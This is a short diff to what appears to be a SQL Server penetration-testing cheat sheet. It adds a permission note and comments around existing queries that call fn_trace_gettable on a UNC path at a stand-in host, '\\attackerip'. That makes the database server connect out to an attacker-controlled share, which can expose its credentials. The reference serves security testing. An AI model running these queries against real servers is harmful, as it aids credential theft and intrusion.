@@ -157,10 +157,13 @@ GO
 </pre>
 
 **sys.fn_trace_gettable**
+Note: Requires ALTER TRACE permission on the server.
 <pre>
+-- Read trace file into temp table
 SELECT * INTO temp_trc  
 FROM fn_trace_gettable('\\attackerip\file.trc', default);  
 
+-- Read trace file 
 SELECT * FROM fn_trace_gettable('\\attackerip\file.trc', default);  
 </pre>
 
